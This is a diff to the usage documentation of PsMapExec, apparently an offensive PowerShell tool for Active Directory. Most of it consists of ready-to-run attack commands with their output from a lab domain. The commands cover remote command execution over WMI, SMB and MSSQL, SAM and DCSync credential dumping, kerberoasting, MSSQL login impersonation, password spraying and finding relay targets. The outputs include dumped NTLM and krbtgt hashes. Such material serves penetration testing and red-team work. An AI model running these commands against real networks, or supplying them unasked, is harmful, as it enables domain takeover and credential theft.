@@ -11,8 +11,9 @@ In the context of PsMapExec, methods refer to the various built-in functions tha
 - [IPMI](#ipmi)  
 - [Kerberoast](#kerberoast)  
 - [LDAP / LDAPS](#ldap--ldaps)  
-- [MSSQL](#mssql)  
-- [Session Hunter](#session-hunter)  
+- [MSSQL](#mssql)   
+- [RDP](#rdp)  
+- [SMBv1](#smbv1)
 - [Spray](#spray)
 
 &nbsp;
@@ -26,9 +27,10 @@ The following methods support command execution and running modules on target sy
 
 * MSSQL
 * SMB
-* SessionHunter
 * WinRM
 * WMI
+
+**Note:** The WMI and SMB methods will warn in the console if there are any issues performing remote cleanup and provide a manual remediation command.
 
 ### Authentication Types
 
@@ -51,21 +53,23 @@ PsMapExec [Method] -Targets All -Ticket [doI.. OR Path to ticket file]
 PsMapExec WMI -Targets All -Username Administrator -Password Password -LocalAuth
 ```
 
+
 ### Command Execution
 
 All currently supported command execution methods support the `-Command`  parameter. The command parameter can be appended to the above Authentication Types to execute given commands as a specified or current user.
 
 ```powershell
-PsMapExec [Method] -Targets All -Command "whoami"
+PsMapExec [Method] -Targets [Targets] -Command "whoami"
 ```
 ```
-PS > PsMapExec wmi -Targets All -Command "whoami"
+PS > PsMapExec wmi -Targets all -Domain "sevenkingdoms.local, essos.local" -Command whoami
 
-WMI   10.10.10.5      SRV2012.security.local        Windows Server 2012 R2 Standard   [+] SUCCESS
-security\moe
+WMI   192.168.56.12   MEEREEN        ESSOS.LOCAL           Windows Server 2016 Standard Evaluation     [-] ACCESS DENIED
+WMI   10.0.2.15       REDKEEP        SEVENKINGDOMS.LOCAL   Windows Server 2019 Standard                [+] SUCCESS
+sevenkingdoms\moe
 
-WMI   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
-security\moe
+WMI   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+sevenkingdoms\moe
 ```
 
 ### Module Execution
@@ -74,17 +78,22 @@ All currently supported command execution methods support the `-Module`  paramet
 
 ```powershell
 # Syntax example
-PsMapExec [Method] -Targets All -Module [Module]
+PsMapExec [Method] -Targets [Targets] -Module [Module]
 ```
 ```
-PS C:\Users\moe> PsMapExec smb -Targets "MSSQL*" -Module sam -ShowOutput
+PS > PsMapExec smb -Targets all -Module sam -ShowOutput -Domain "sevenkingdoms.local, essos.local"
 
-SMB   10.10.10.17     MSSQL01.security.local        Windows Server 2022 Standard      [+] SUCCESS
+SMB   192.168.56.23   BRAAVOS        ESSOS.LOCAL           Windows Server 2016 Standard Evaluation     [-] ACCESS DENIED
+SMB   192.168.56.12   MEEREEN        ESSOS.LOCAL           Windows Server 2016 Standard Evaluation     [-] ACCESS DENIED
+SMB   10.0.2.15       REDKEEP        SEVENKINGDOMS.LOCAL   Windows Server 2019 Standard                [+] SUCCESS
 Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
-MSSQL_Admin:1000:aad3b435b51404eeaad3b435b51404ee:9bff06fe611486579fb74037890fda96:::
 
-SMB   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
-Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+SMB   192.168.56.21   THE-EYRIE      SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:f94d37691e2275ee2541960677262f15:::
+vagrant:1000:aad3b435b51404eeaad3b435b51404ee:e02bc503339d51f71d913c245d35b50b:::
+
+SMB   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:c66d72021a2d4744409969a581a1705e:::
 ```
 
 &nbsp;
@@ -101,25 +110,25 @@ Performs DCSync against specified Domain Controller(s). Output is stored in `$pw
 
 ```powershell
 # Target a specific DC
-PsMapExec dcsync -Targets DC01.security.local -ShowOutput
+PsMapExec dcsync -Targets redkeep.sevenkingdoms.local -ShowOutput
 
-# Target all DCs (Syncs all accounts, on all DCs)(Should probably disallow this)
-PsMapExec dcsync -Targets DCs -ShowOutput
+# Target all DCs (Syncs all accounts, on all DCs, on all domains)(noisy as fuck)
+PsMapExec dcsync -Targets DCs -Domain "sevenkingdoms.local, essos.local" -ShowOutput
 ```
 &nbsp;
 > Example Output 
 ```
-PS > PsMapExec dcsync -Targets DC01.security.local -ShowOutput
+PS > PsMapExec dcsync -Targets redkeep.sevenkingdoms.local -ShowOutput
 
-DCSync   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+DCSYNC   10.0.2.15   REDKEEP   SEVENKINGDOMS.LOCAL   Windows Server 2019 Standard   [+] SUCCESS
 
-SECURITY-CA$::aad3b435b51404eeaad3b435b51404ee:6e0028f4965e20e922fde677e40f9831:::
-krbtgt::aad3b435b51404eeaad3b435b51404ee:bca1f3ee9cb3b27da08a2d754fffff7d:::
-WS-APPLOCKER$::aad3b435b51404eeaad3b435b51404ee:8d827964afd7526ebd1c9fddbd85f899:::
-MSSQL02$::aad3b435b51404eeaad3b435b51404ee:b58cff1e40f33c061af24cd485a07f33:::
-WS07$::aad3b435b51404eeaad3b435b51404ee:7ed1fcc31ab5610452604c4644b3c7e0:::
-SRV2012$::aad3b435b51404eeaad3b435b51404ee:d167e284b82d44414b3eb49cab3c98db:::
-Administrator::aad3b435b51404eeaad3b435b51404ee:602f5c34346bc946f9ac2c0922cd9ef6:::
+NORTH$::aad3b435b51404eeaad3b435b51404ee:72a0db22de74fd97ac020696517ba98c:::
+ESSOS$::aad3b435b51404eeaad3b435b51404ee:e71e8cb00ca7a2254f8fe204c710b8c0:::
+krbtgt::aad3b435b51404eeaad3b435b51404ee:47ccccaecaa6f9ecdc7ce48b9c0342cf:::
+Administrator::aad3b435b51404eeaad3b435b51404ee:c66d72021a2d4744409969a581a1705e:::
+DRAGONSTONE$::aad3b435b51404eeaad3b435b51404ee:0024da62a19d7635b03a65137de1bca2:::
+CASTERLYROCK$::aad3b435b51404eeaad3b435b51404ee:5a20e2cf4caa7e42df6b532fff52e8c7:::
+Evil_ICao$::aad3b435b51404eeaad3b435b51404ee:b1effe2f03bbd311da2ddb229e4359f6:::
 
 Parsing Results
 
@@ -130,14 +139,14 @@ It is also possible to only sync a single user. It is highly recommended to ensu
 
 
 ```powershell
-PsMapExec dcsync -Targets DC01.security.local -option "dcsync:security\krbtgt" -ShowOutput
+PsMapExec dcsync -Targets redkeep.sevenkingdoms.local -option "dcsync:security\krbtgt" -ShowOutput
 ```
 &nbsp;
 > Example Output (Single User)
 ```
-PS > PsMapExec dcsync -Targets DC01.security.local -option "dcsync:security\krbtgt" -ShowOutput
+PS > PsMapExec dcsync -Targets redkeep.sevenkingdoms.local -option "dcsync:security\krbtgt" -ShowOutput
 
-DCSync   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+DCSYNC   10.0.2.15   REDKEEP   SEVENKINGDOMS.LOCAL   Windows Server 2019 Standard   [+] SUCCESS
 
 < -- Snip -->
 
@@ -146,15 +155,15 @@ DCSync   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+
 SAM Username         : krbtgt
 Account Type         : 30000000 ( USER_OBJECT )
 User Account Control : 00000202 ( ACCOUNTDISABLE NORMAL_ACCOUNT )
-Account expiration   : 
-Password last change : 17/05/2025 11:36:26
-Object Security ID   : S-1-5-21-1201573619-2117991115-2379797238-502
+Account expiration   :
+Password last change : 9/9/2025 9:05:30 PM
+Object Security ID   : S-1-5-21-4056014253-3096967110-678733760-502
 Object Relative ID   : 502
 
 Credentials:
-  Hash NtLm: bca1f3ee9cb3b27da08a2d754fffff7d
-    ntlm- 0: bca1f3ee9cb3b27da08a2d754fffff7d
-    lm  - 0: 327d0b3e9bd74fc308bef6164bd10393
+  Hash NtLm: 47ccccaecaa6f9ecdc7ce48b9c0342cf
+    ntlm- 0: 47ccccaecaa6f9ecdc7ce48b9c0342cf
+    lm  - 0: 0129ef7692056e177f0e668e266d16f2
 
 < -- Snip -->
 ```
@@ -175,7 +184,7 @@ Output for systems which do not require SMB signing will be stored in `$pwd\PME\
 ### Usage
 
 ```powershell
-PsMapExec GenRelayList -Targets All
+PsMapExec GenRelayList -Targets [Targets]
 ```
 
 By default, the results are parsed and a list of hostnames are written to disk in the PME folder for all hosts which do not require signing.
@@ -183,14 +192,13 @@ By default, the results are parsed and a list of hostnames are written to disk i
 
 > Example Output
 ```
-PS > PsMapExec GenRelayList -Targets All -Domain Security.local
+PS > PsMapExec GenRelayList -Targets All -Domain "Security.local, essos.local"
 
-GenRelayList   10.10.10.111    DC02.security.local           Windows Server 2019 Standard      [-] SMB Signing Required
-GenRelayList   10.10.10.100    DC01.security.local           Windows Server 2022 Standard      [-] SMB Signing Required
-GenRelayList   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [+] SMB Signing not Required
-GenRelayList   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SMB Signing not Required
-GenRelayList   10.10.10.5      SRV2012.security.local        Windows Server 2012 R2 Standard   [+] SMB Signing not Required
-GenRelayList   10.10.10.17     MSSQL01.security.local        Windows Server 2022 Standard      [-] SMB Signing Required
+SMB   10.0.2.15       REDKEEP        SEVENKINGDOMS.LOCAL   Windows Server 2019 Standard                [+] REQUIRED
+SMB   192.168.56.12   MEEREEN        ESSOS.LOCAL           Windows Server 2016 Standard Evaluation     [+] REQUIRED
+SMB   192.168.56.23   BRAAVOS        ESSOS.LOCAL           Windows Server 2016 Standard Evaluation     [-] NOT REQUIRED
+SMB   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] REQUIRED
+SMB   192.168.56.21   THE-EYRIE      SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [-] NOT REQUIRED
 
 Success Count    : 3
 Script Completed : 08:18:34
@@ -236,6 +244,7 @@ A username and hash combination can also be provided for authentication. The fol
 ```powershell
 PsMapExec Inject -Username [User] -Hash [Hash] -Domain [Domain]
 ```
+&nbsp;
 
 #### Username and Password
 
@@ -324,7 +333,7 @@ PsMapExec IPMI -Targets All -Option IPMI:admin
 
 <h2 id="kerberoast">> Kerberoast</h2>
 
-This method will connect targeted domain and perform kerberoasting on eligible accounts. This method also supprots targeted, single user roasting where required. Depending on the encryption type retrieved, PsMapExec will store collected hashes in two seperate files in a hashcat format ready for password cracking.
+This method will connect to the targeted domain and perform kerberoasting on eligible accounts. This method also supprots targeted, single user roasting where required. Depending on the encryption type retrieved, PsMapExec will store collected hashes in two seperate files in a hashcat format ready for password cracking.
 
 **Primary Purpose:** Kerberoasting
 
@@ -343,7 +352,7 @@ Output is stored in: `$PWD\PME\Kerberoast`
 Obtain all Kerberoastable users from target domain
 
 ```powershell
-PsMapExec kerberoast -Domain dev.security.local -ShowOutput
+PsMapExec kerberoast -Domain [Domain] -ShowOutput
 ```
 > Example Output 
 ```
@@ -369,6 +378,8 @@ $krb5tgs$23$*dev_user_2$dev.security.local$cifs/9Dl1TKMroOy2EtLN.domain.com*$265
 
 < -- Snip -->
 ```
+
+&nbsp;
 
 Single user specification
 
@@ -403,24 +414,24 @@ This method is used for performing authentication to LDAP servers. Refer to the 
 
 ### Usage
 
-**Note:** Use "LDAP" for the mthod name when uncencrypted LDAP connections to port 389 are required. Otherwise it is recommended to use "LDAPS" to connect to port 636 for encrypted communications.
+**Note:** Use "LDAP" for the method name when uncencrypted LDAP connections to port 389 are required. Otherwise it is recommended to use "LDAPS" to connect to port 636 for encrypted communications.
 
 Simply check current user authentication to LDAP
 ```powershell
 # Check authentication with current user credentials
-PsMapExec LDAP -Targets DC01
+PsMapExec LDAP -Targets [Targets]
 
 # Execute modules as current user
-PsMapExec LDAP -Targets DC01 -Module [Module]
+PsMapExec LDAP -Targets [Targets] -Module [Module]
 
 # Check authentication with alternate credentials
-PsMapExec LDAP -Targets DC01 -Username Moe -Password Password123
+PsMapExec LDAP -Targets [Targets] -Username [User] -Password [Password]
 
 # Check authentication with alternate hash
-PsMapExec LDAP -Targets DC01 -Username Moe -Hash 602F5C34346BC946F9AC2C0922CD9EF6
+PsMapExec LDAP -Targets [Targets] -Username [User] -Hash [Hash]
 
 # Check authentication with alternate credentials (ticket) against all Domain Controllers over LDAPS
-PsMapExec LDAPS -Targets DCs -Ticket doIF+DCCBfSgAwIBBaEDA...
+PsMapExec LDAPS -Targets DCs -Ticket "doIF+DCCBfSgAwIBBaEDA..."
 ```
 
 
@@ -431,7 +442,7 @@ PsMapExec LDAPS -Targets DCs -Ticket doIF+DCCBfSgAwIBBaEDA...
 
 <h2 id="mssql">> MSSQL</h2>
 
-The MSSQL method will identify MSSQL servers within the targeted domain and attempt to authenticate to each instance, either as the current user context or with provided local authentication credentials. Command execution is supported.
+The MSSQL method will identify MSSQL servers within the targeted domain and attempt to authenticate to each one, either as the current user context or with provided local authentication credentials. Command execution is supported.
 
 **Primary Purpose:** Command execution and access checking on MSSQL servers.
 
@@ -439,68 +450,147 @@ The MSSQL method will identify MSSQL servers within the targeted domain and atte
 
 #### Authentication Types
 
-The MSSQL module supports the following authentication types
+The MSSQL method supports the following authentication types
 
 ```powershell
 # Current user
-PsMapExec MSSQL -Targets All
+PsMapExec MSSQL -Targets [Targets]
 
 # Local Authentication (Authenticates through SQL Server login)
-PsMapExec MSSQL -Targets All -Username SA -Password Password123 -LocalAuth
+PsMapExec MSSQL -Targets [All] -Username [User] -Password [Password] -LocalAuth
 ```
 
-#### Status messages
+Where possible successful authentication to a MSSQL instance will advise which user you are authenticated as:
 
-Status messages are returned to the console to indicate what level of access we may have to a specified instance.
+```
+PS > PsMapExec MSSQL -Targets all -Domain "north.sevenkingdoms.local" -Username moe@sevenkingdoms.local -Password Password123
 
-```powershell
-[+] ACCESSIBLE INSTANCE # The instance is accessible, without sysadmin rights
-[-] ACCESS DENIED       # Access is denied to the instance
-[+] SYSADMIN            # You are a sysadmin on the instance, try executing commands
+MSSQL   192.168.56.22   CASTELBLACK    NORTH.SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] AUTHENTICATED AS SEVENKINGDOMS\Moe
+```
+
+PsMapExec will also advise when you are operating in the context of a SYSADMIN.
+
+```
+PS > PsMapExec MSSQL -Targets all -Domain "north.sevenkingdoms.local" -Username sa -Password Password123 -LocalAuth
+
+MSSQL   192.168.56.22   CASTELBLACK    NORTH.SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] AUTHENTICATED AS sa (SYSADMIN)
 ```
 
 #### Command Execution
 
-If you have sysadmin rights you can supply the `-Command` parameter to PsMapExec. ***xp\_cmdshell*** needs to be enabled to perform command execution, if it is not, PsMapExec will attempt to enable it and, after doing so will revert xp\_cmdshell to its original state.
+If you have sysadmin rights you can supply the `-Command` or `-Module` parameter to PsMapExec. ***xp\_cmdshell*** needs to be enabled to perform command execution, if it is not, PsMapExec will attempt to enable it and, after doing so will revert xp\_cmdshell to its original state.
 
-```powershell
-PsMapExec MSSQL -Targets All -Command "whoami"
+```
+PS > PsMapExec MSSQL -Targets all -Domain "north.sevenkingdoms.local" -Username sa -Password Password123 -LocalAuth -command whoami
+
+MSSQL   192.168.56.22   CASTELBLACK    NORTH.SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] AUTHENTICATED AS sa (SYSADMIN)
+
+north\sql_svc
 ```
 
+#### Impersonation
+
+PsMapExec supports impersonation through MSSQL. This is handled via the ```-Impersonate``` parameter.
+
+- ```-Impersonate enumerate``` -> Enumerate authenticating user impersonation rights
+
+```
+PS > PsMapExec MSSQL -Targets all -Domain "north.sevenkingdoms.local" -Username moe@sevenkingdoms.local -Password Password123 -Impersonate enumerate
+
+MSSQL   192.168.56.22   CASTELBLACK    NORTH.SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] AUTHENTICATED AS SEVENKINGDOMS\Moe
+
+IMPERSONATION RIGHTS
+
+Login             CanImpersonate      State  ID
+-----             --------------      -----  --
+SEVENKINGDOMS\Moe sa                  GRANT   1
+SEVENKINGDOMS\Moe NORTH\brandon.stark GRANT 269
+```
+
+The name of a user to imersponate can also be provided. If the impersonated account has SYSADMIN privileges, then command execution is also supported.
+- ```-Impersonate sa``` -> Impersonate the given user account
+```
+PS > PsMapExec MSSQL -Targets all -Domain "north.sevenkingdoms.local" -Username moe@sevenkingdoms.local -Password Password123 -Impersonate sa -Command whoami
+
+MSSQL   192.168.56.22   CASTELBLACK    NORTH.SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] AUTHENTICATED AS sa (SYSADMIN)
+
+north\sql_svc
+```
 
 &nbsp;
 
 &nbsp;
 
-<h2 id="session-hunter">> Session Hunter</h2>
+<h2 id="rdp">> RDP</h2>
 
-PsMapExec supports Leo4j's [Invoke-SessionHunter](https://github.com/Leo4j/Invoke-SessionHunter). The SessionHunter method identifies systems with privileged or administrative user sessions, checks whether the current or provided user credentials have administrative access, and, if so, continues with command execution.
+Performs authentication against RDP services against selected targets. 
 
-This is an ideal method through which to filter target acquisition to isolate only the most pertinent targets.
+**Primary Purpose:** Authentication verification of targets
 
-**Primary Purpose:** Command execution on systems that are likely to contain sensitive account credentials
-
+**Note:** Hash and Ticket authentication is not supported for this method.
 
 ### Usage
 
 ```powershell
-# Without command execution (Check Access)
-PsMapExec SessionHunter -Targets [Targets]
+# Domain Authentication
+PsMapExec RDP -Targets [Targets] -Domain [Domain] -Username [User] -Password [Password]
 
-# With command execution
-PsMapExec SessionHunter -Targets [Targets] -Command "whoami"
+# Local Authentication
+PsMapExec RDP -Targets [Targets] -Domain [Domain] -Username [User] -Password [Password] -LocalAuth
+```
+> Example Output
+```
+PS > psmapexec RDP -Targets all -Domain "sevenkingdoms.local, north.sevenkingdoms.local" -Username moe@sevenkingdoms.local -Password Password123
 
-# With modules
-PsMapExec SessionHunter -Targets [Targets] -Module [Module]
+RDP   192.168.56.22   CASTELBLACK    north.sevenkingdoms.local   Windows Server 2019 Datacenter Evaluation   [*] CREDSSP ERROR
+RDP   192.168.56.11   WINTERFELL     north.sevenkingdoms.local   Windows Server 2019 Datacenter Evaluation   [-] ACCESS DENIED
+RDP   192.168.56.21   THE-EYRIE      sevenkingdoms.local         Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+RDP   192.168.56.10   KINGSLANDING   sevenkingdoms.local         Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
 ```
 
 &nbsp;
 
 &nbsp;
 
+
+<h2 id="smbv1">> SMBv1</h2>
+
+Performs a simple packet level check against the specified hosts to determine if SMBv1 is enabled.
+
+Output for systems which do not require SMB signing will be stored in `$pwd\PME\SMB\SMBv1\SigningNotRequired.txt`
+
+**Primary Purpose:** Identification of systems for SMBv1 status
+
+### Usage
+
+```powershell
+PsMapExec SMBv1 -Targets [Targets] -Domain [Domain]
+```
+
+By default, the results are parsed and a list of FQDNs are written to disk in the PME folder for all hosts which have SMBv1 enabled.
+
+
+> Example Output
+```
+PS > PsMapExec SMBv1 -Targets all -Domain "sevenkingdoms.local, essos.local, north.sevenkingdoms.local"
+
+SMB   192.168.56.12   MEEREEN        ESSOS.LOCAL                 Windows Server 2016 Standard Evaluation     [-] SMBv1 ENABLED
+SMB   192.168.56.11   WINTERFELL     NORTH.SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [+] SMBv1 DISABLED
+SMB   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL         Windows Server 2019 Datacenter Evaluation   [+] SMBv1 DISABLED
+SMB   10.0.2.15       REDKEEP        SEVENKINGDOMS.LOCAL         Windows Server 2019 Standard                [+] SMBv1 DISABLED
+```
+
+
+&nbsp;
+
+&nbsp;
+
+
 <h2 id="spray">> Spray</h2>
 
 The spray method offers various credential spraying techniques. PsMapExec is designed to respect the domain's default account lockout threshold, helping to prevent user lockouts. However, it does **not** account for fine-grained password policies (FGPPs). It’s recommended to verify whether FGPPs are in use within the environment, as they could lead to unintended account lockouts during spraying.
+
+**Note:** Successfully sprayed users are redacted from future spraying attempts in order to reduce unnecessary risk of lock out and requests to the Domain Controller.
 
 **Primary Purpose:** Account validation through credential spraying
 
@@ -570,33 +660,43 @@ PsMapExec Spray -SprayPassword [Password] -SuccessOnly
 > Example Output
 
 ```
-PS > PsMapExec spray -domain security.local -SprayPassword Password123
+PS > PsMapExec spray -domain sevenkingdoms.local -SprayPassword Password123
 
- - Lockout Threshold  : 20
- - Safety Limit value : 18
- - Removed disabled accounts from spraying
+ - Targeted Domain    : sevenkingdoms.local
+ - Lockout Threshold  : 5
+ - Safety Limit value : 4
 
 [*] Spraying with password value: Password123
 
-[-] security.local\Administrator
-[+] security.local\Moe
-[+] security.local\mendez
-[+] security.local\yap-yap
-[+] security.local\arbiter
-[-] security.local\Foehammer
-[-] security.local\NobleSix
-[+] security.local\Protected
+[*] cersei.lannister          -> Limit
+[*] lord.varys                -> Limit
+[*] tyron.lannister           -> Limit
+[*] robert.baratheon          -> Limit
+[*] renly.baratheon           -> Limit
+[*] jaime.lannister           -> Limit
+[*] tywin.lannister           -> Limit
+[*] stannis.baratheon         -> Limit
+[*] maester.pycelle           -> Limit
+[*] joffrey.baratheon         -> Limit
+[+] low_priv_2                -> Success
+[+] admin_2                   -> Success
+[+] Moe                       -> Success
+[*] robin.arryn               -> Limit
+[+] low_priv                  -> Success
+[-] lysa.arryn                -> Failure
+[*] Administrator             -> Limit
+[*] vagrant                   -> Limit
+[*] petyer.baelish            -> Limit
 
 
-[*] Valid credential pairs 
- 
-[+] security.local\Moe
-[+] security.local\mendez
-[+] security.local\yap-yap
-[+] security.local\arbiter
-[+] security.local\Protected
+[*] Successful accounts in target domain sevenkingdoms.local
 
-[*] Output written to C:\Users\moe\PME\Spraying
+[+] sevenkingdoms.local\low_priv_2
+[+] sevenkingdoms.local\admin_2
+[+] sevenkingdoms.local\Moe
+[+] sevenkingdoms.local\low_priv
+
+[*] Output written to C:\Users\moe\Desktop\PME\Spraying
 ```
 
 <h2 id="vnc">> VNC</h2>
@@ -610,15 +710,16 @@ This method simply performs a "no auth" check on any identified VNC servers.
 
 ```powershell
 # Check for VNC no auth on all systems in the domain
-PsMapExec VNC -Target all -Domain Security.local
+PsMapExec VNC -Target [Targets] -Domain [Domain]
 ```
 
 > Example Output
 ```
-PS > PsMapExec vnc -Targets ALL -Domain security.local
+PS > PsMapExec vnc -Targets ALL -Domain sevenkingdoms.local
 
-VNC   10.10.10.27     MSSQL01.security.local       Windows Server 2022 Standard   [+] AUTH NOT REQUIRED
-VNC   10.10.10.32     MSSQL02.security.local       Windows Server 2022 Standard   [-] AUTH REQUIRED
+VNC   10.0.2.15       REDKEEP        SEVENKINGDOMS.LOCAL   Windows Server 2019 Standard                [+] AUTH NOT REQUIRED
+VNC   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [-] AUTH REQUIRED
+VNC   192.168.56.21   THE-EYRIE      SEVENKINGDOMS.LOCAL   Windows Server 2019 Datacenter Evaluation   [-] AUTH REQUIRED
 ```
 
 &nbsp;
